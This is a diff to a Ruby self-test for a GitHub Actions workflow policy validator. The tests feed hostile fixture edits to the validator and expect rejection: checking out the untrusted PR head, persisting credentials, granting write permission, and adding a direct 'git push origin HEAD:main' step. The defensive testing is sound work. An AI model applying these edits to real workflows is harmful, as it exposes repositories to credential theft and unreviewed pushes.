+      if REQUIRED_RELEASE_WORKFLOWS.include?(name)
+        FileUtils.rm(installed)
+        expect_rejected("required release workflow #{name} cannot disappear", /missing required workflows/) do
+          validate_repo(tmp, announce: false)
+        end
+      end
+      if original_installed
+        File.write(installed, original_installed)
+      elsif File.file?(installed)
+        FileUtils.rm(installed)
+      end
+    end
+
     plugin = File.join(tmp, ".github/workflows/plugin-bump-check.yml")
     original = File.read(plugin)
     # Every hostile edit of a real workflow goes through fixture_sub (zheref/
@@ -2890,6 +3360,26 @@ def self_test(root)
     start_step = "Start required check on the exact PR head"
     policy_step = "Enforce workflow runner policy from trusted workflow revision"
     guard_step = "Plugin-bump guard check"
+    pr_guard = original.sub(/^  pull_request_target:$/, "  pull_request:")
+                       .gsub(/^        uses: actions\/checkout@v7$/, "        uses: #{READINESS_RENDERED_CHECKOUT}")
+                       .gsub("ref: #{GITHUB_SHA_REF}", "ref: #{BASE_SHA_REF}")
+    File.write(plugin, pr_guard)
+    validate_repo(tmp, announce: false)
+    puts "workflow-runner-policy: pull_request guard fixture passed"
+    trusted_step = PULL_REQUEST_CHECKOUT_STEPS.keys.last
+    [
+      ["missing the fork guard", /^    if: .*\n/, "", nil, /same-repository job guard/],
+      ["extra write permission", "contents: read", "contents: write", nil, /grants contents: write/],
+      ["extra read permission", "contents: read", "contents: read\n  issues: read", nil, /declared permissions/],
+      ["floating checkout", "uses: #{READINESS_RENDERED_CHECKOUT}", "uses: actions/checkout@v7", trusted_step, /uses must be exactly the frozen form/],
+      ["checkout from the head", BASE_SHA_REF, '${{ github.event.pull_request.head.sha }}', trusted_step, /with ref must be exactly the frozen form/],
+      ["checkout from github.sha", BASE_SHA_REF, GITHUB_SHA_REF, trusted_step, /with ref must be exactly the frozen form/],
+      ["persisted credentials", "persist-credentials: false", "persist-credentials: true", trusted_step, /with persist-credentials must be exactly the frozen form/],
+      ["both PR events", "  pull_request:\n", "  pull_request_target:\n    types: [opened]\n  pull_request:\n", nil, /trigger set changed/]
+    ].each do |label, from, to, step, reason|
+      hostile.call("pull_request #{label}", plugin, pr_guard, from, to, step: step, reason: reason)
+    end
+    File.write(plugin, original)
     trailer_step = TRAILER_GUARD_STEP
     trailer_start = original.index("      - name: #{trailer_step}\n")
     trailer_end = original.index("      - name: Finish required check on the exact PR head\n", trailer_start) if trailer_start
@@ -2919,7 +3409,7 @@ def self_test(root)
           runs-on: ubuntu-latest
           steps: []
     YAML
-    expect_rejected("new workflow with an unexpected event") { validate_repo(tmp) }
+    expect_rejected("new workflow with an unexpected event", /carries undeclared workflow\(s\): untrusted-new\.yml/) { validate_repo(tmp) }
 
     FileUtils.rm(extra)
     hostile.call("changed pull_request_target types", plugin, original, /^    types: \[.*\]\n/, "    types: [closed]\n")
@@ -2958,10 +3448,11 @@ def self_test(root)
 
     File.write(plugin, original)
     surface = File.join(tmp, ".github/workflows/surface-mirror-check.yml")
+    surface_original = File.read(surface)
     FileUtils.rm(surface)
     expect_rejected("missing required workflow") { validate_repo(tmp) }
 
-    FileUtils.cp(File.join(root, ".github/workflows/surface-mirror-check.yml"), surface)
+    File.write(surface, surface_original)
     File.write(extra, "name: first\nname: second\non:\n  pull_request_target:\njobs: {}\n")
     expect_rejected("duplicate YAML key") { validate_repo(tmp) }
     # An empty or comment-only workflow file is a policy line, never a backtrace (zheref/hatsu#289 item 2);
@@ -2974,7 +3465,7 @@ def self_test(root)
     File.write(plugin, original)
     File.write(extra, "name: first\nname: second\non:\n  pull_request_target:\njobs: {}\n")
     # The drift step's live form is one of the admitted forms (zheref/hatsu#289 item 2, #597 step 1) and a tampered body is refused.
-    live_surface = Psych.parse_file(File.join(root, ".github/workflows/surface-mirror-check.yml"))
+    live_surface = Psych.parse_file(File.join(root, ".github/workflows", installed_names.fetch("surface-mirror-check.yml")))
     live_steps = mapping(mapping(mapping(live_surface.root, "surface").fetch("jobs"), "jobs").fetch("surface-mirror-check"), "surface-mirror-check").fetch("steps")
     live_drift = live_steps.children.map { |s| mapping(s, "self-test step") }.find { |s| scalar(s["name"]) == DRIFT_STEP }
     require_frozen_step(live_drift, [DRIFT_FROZEN_GUARD, DRIFT_FROZEN_GUARD_NEXT], "self-test live drift step")
@@ -3662,9 +4153,18 @@ def self_test(root)
     templated_regenerate_source = File.join(root, "templates/surface-mirror-regenerate.yml")
     regenerate_source = File.exist?(installed_regenerate_source) ? installed_regenerate_source : templated_regenerate_source
     regenerate = File.join(tmp, ".github/workflows/surface-mirror-regenerate.yml")
-    regenerate_original = File.read(regenerate_source)
     FileUtils.cp(regenerate_source, regenerate)
+    sync_builder.call(workflows)
+    regenerate_original = File.read(regenerate)
     validate_repo(tmp, announce: false)
+    guard_path_pattern = /^( +)- ['"]?#{Regexp.escape(REGENERATE_GUARD_PATH.delete_suffix(".yml"))}(?:-pr)?\.yml['"]?$/
+    fail_policy("self-test: missing guard path in the regenerate filter") unless regenerate_original.match?(guard_path_pattern)
+    File.write(regenerate, regenerate_original.sub(REGENERATE_GUARD_PATH, REGENERATE_RENAMED_GUARD_PATH))
+    expect_rejected("regenerate filter misses the installed guard", /push paths changed/) { validate_repo(tmp, announce: false) }
+    both_guard_paths = regenerate_original.sub(guard_path_pattern, "\\1- #{REGENERATE_GUARD_PATH}\n\\1- #{REGENERATE_RENAMED_GUARD_PATH}")
+    File.write(regenerate, both_guard_paths)
+    expect_rejected("regenerate path filter names both guard paths", /push paths changed/) { validate_repo(tmp, announce: false) }
+    File.write(regenerate, regenerate_original)
 
     # #209 step two: the shared script is installed and the old in-workflow
     # argument loop must no longer be an admitted builder form.
@@ -3706,9 +4206,10 @@ def self_test(root)
                  "branch: bot/surface-mirror-regenerate", "branch: main", step: pr_step)
     hostile.call("regenerate job carries an if guard that does not exist on push/workflow_dispatch", regenerate, regenerate_original,
                  "jobs:\n  regenerate:\n", "jobs:\n  regenerate:\n    if: ${{ true }}\n")
+    main_checkout = regenerate_original[/^        uses: actions\/checkout@.*$/]
     hostile.call("regenerate workflow pushes directly with git instead of only opening a PR", regenerate, regenerate_original,
-                 %Q{      - name: Checkout main\n        uses: actions/checkout@v7\n        with:\n          ref: main\n          persist-credentials: false\n},
-                 %Q{      - name: Checkout main\n        uses: actions/checkout@v7\n        with:\n          ref: main\n          persist-credentials: false\n\n      - name: Push straight to main\n        shell: bash\n        run: |\n          git push origin HEAD:main\n},
+                 %Q{      - name: Checkout main\n#{main_checkout}\n        with:\n          ref: main\n          persist-credentials: false\n},
+                 %Q{      - name: Checkout main\n#{main_checkout}\n        with:\n          ref: main\n          persist-credentials: false\n\n      - name: Push straight to main\n        shell: bash\n        run: |\n          git push origin HEAD:main\n},
                  step: "Push straight to main")
 
     # The shape since step two (zheref/hatsu#165): one cleanup step after the PR
@@ -4356,11 +4857,9 @@ def self_test(root)
     # Step one judged the staged copy at templates/ as if installed; that copy left
     # with the landing, so the installed file is the one judged here. Guarded by its
     # own File.file? only, beside the prose-size block, not inside it.
-    canon_source = File.join(root, ".github/workflows", CANON_LINT_WORKFLOW)
-    if File.file?(canon_source)
-      canon = File.join(tmp, ".github/workflows", CANON_LINT_WORKFLOW)
-      canon_original = File.read(canon_source)
-      File.write(canon, canon_original)
+    canon = File.join(tmp, ".github/workflows", CANON_LINT_WORKFLOW)
+    if File.file?(canon)
+      canon_original = File.read(canon)
       validate_repo(tmp, announce: false)
       FileUtils.rm(canon)
       expect_rejected("#{CANON_LINT_WORKFLOW} missing") { validate_repo(tmp) }
@@ -4481,7 +4980,14 @@ def self_test(root)
             FileUtils.cp_r(File.join(root, "templates"), entry_root)
             FileUtils.mkdir_p(File.join(entry_root, "scripts"))
             FileUtils.cp(File.join(root, "scripts/readiness_ci_verdict.mts"), File.join(entry_root, "scripts"))
-            File.write(File.join(entry_root, ".github/workflows", CANON_LINT_WORKFLOW), workflow)
+            File.write(File.join(entry_root, ".github/workflows", installed_names.fetch(CANON_LINT_WORKFLOW)), workflow)
+            if label == "Nen"
+              PORTABLE_HOSTED_ALIASES.each do |replacement, original|
+                next if installed_names.fetch(original) == replacement
+                FileUtils.mv(File.join(entry_root, ".github/workflows", original), File.join(entry_root, ".github/workflows", replacement))
+              end
+            end
+            sync_builder.call(File.join(entry_root, ".github/workflows"))
             out, status = Open3.capture2e({ "HATSU_POLICY_CANON_ENTRYPOINT_CHILD" => "1" },
                                          RbConfig.ruby, File.expand_path(__FILE__), "--self-test", entry_root)
             workflow_count = Dir.glob(File.join(entry_root, ".github/workflows/*.{yml,yaml}")).length
@@ -4498,7 +5004,7 @@ def self_test(root)
           end
           FileUtils.mkdir_p(File.join(entry_root, "scripts"))
           FileUtils.cp(File.join(root, "scripts/readiness_ci_verdict.mts"), File.join(entry_root, "scripts"))
-          File.write(File.join(entry_root, ".github/workflows/pr-readiness.yml"), non_cancelling_frozen)
+          File.write(File.join(entry_root, ".github/workflows", installed_names.fetch("pr-readiness.yml")), non_cancelling_frozen)
           out, status = Open3.capture2e({ "HATSU_POLICY_CANON_ENTRYPOINT_CHILD" => "1" },
                                        RbConfig.ruby, File.expand_path(__FILE__), "--self-test", entry_root)
           workflow_count = Dir.glob(File.join(entry_root, ".github/workflows/*.{yml,yaml}")).length
@@ -4511,7 +5017,7 @@ def self_test(root)
           Dir.glob(File.join(root, ".github/workflows/*.{yml,yaml}")).each do |path|
             FileUtils.cp(path, File.join(consumer_root, ".github/workflows"))
           end
-          consumer_readiness = File.join(consumer_root, ".github/workflows/pr-readiness.yml")
+          consumer_readiness = File.join(consumer_root, ".github/workflows", installed_names.fetch("pr-readiness.yml"))
           File.write(consumer_readiness, non_cancelling_rendered)
           validate_repo(consumer_root, announce: false)
           validate_workflow(consumer_readiness, hatsu: false, require_non_cancelling_readiness: true)
